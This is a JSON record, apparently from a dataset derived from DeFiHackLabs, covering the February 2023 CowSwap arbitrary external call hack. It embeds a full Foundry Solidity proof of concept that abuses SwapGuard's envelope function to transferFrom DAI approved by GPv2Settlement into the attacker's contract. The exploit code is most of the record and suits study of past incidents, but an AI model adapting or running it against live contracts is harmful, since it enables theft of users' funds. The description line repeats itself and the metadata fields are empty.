@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230207_cowswap",
+  "slug": "cowswap_arbitraryextern",
+  "vuln_type": "Arbitrary External Call Vulnerability",
+  "protocol_name": "- CowSwap",
+  "attack_date": "2023-02-07",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- CowSwap - Arbitrary External Call Vulnerability - Lost: ~$120k - Lost: ~$120k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/MevRefund/status/1622793836291407873\n// https://twitter.com/peckshield/status/1622801412727148544\n// @TX\n// https://etherscan.io/tx/0x90b468608fbcc7faef46502b198471311baca3baab49242a4a85b73d4924379b\ninterface SwapGuard {\n    struct Data {\n        address target;\n        uint256 value;\n        bytes callData;\n    }\n\n    function envelope(\n        Data[] calldata interactions,\n        address vault,\n        IERC20[] calldata tokens,\n        uint256[] calldata tokenPrices,\n        int256[] calldata balanceChanges,\n        uint256 allowedLoss\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 DAI = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);\n    SwapGuard swapGuard = SwapGuard(0xcD07a7695E3372aCD2B2077557DE93e667B92bd8);\n    address GPv2Settlement = 0x9008D19f58AAbD9eD0D60971565AA8510560ab41;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 16_574_048);\n        vm.label(address(DAI), \"DAI\");\n        vm.label(address(swapGuard), \"SwapGuard\");\n        vm.label(address(GPv2Settlement), \"GPv2Settlement\");\n    }\n\n    function testExploit() external {\n        uint256 amount = DAI.balanceOf(GPv2Settlement);\n        if (DAI.allowance(GPv2Settlement, address(swapGuard)) < amount) {\n            amount = DAI.allowance(GPv2Settlement, address(swapGuard));\n        }\n        bytes memory callDatas =\n            abi.encodeWithSignature(\"transferFrom(address,address,uint256)\", GPv2Settlement, address(this), amount);\n        SwapGuard.Data[] memory interactions = new SwapGuard.Data[](1);\n        interactions[0] = SwapGuard.Data({target: address(DAI), value: 0, callData: callDatas});\n        address vault = address(this);\n        IERC20[] memory tokens = new IERC20[](1);\n        tokens[0] = DAI;\n        uint256[] memory tokenPrices = new uint256[](1);\n        tokenPrices[0] = 0;\n        int256[] memory balanceChanges = new int256[](1);\n        balanceChanges[0] = 0;\n        uint256 allowedLoss = type(uint256).max;\n        swapGuard.envelope(interactions, vault, tokens, tokenPrices, balanceChanges, allowedLoss);\n\n        emit log_named_decimal_uint(\"Attacker DAI balance after exploit\", DAI.balanceOf(address(this)), DAI.decimals());\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/CowSwap_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$120k"
+  }
+}
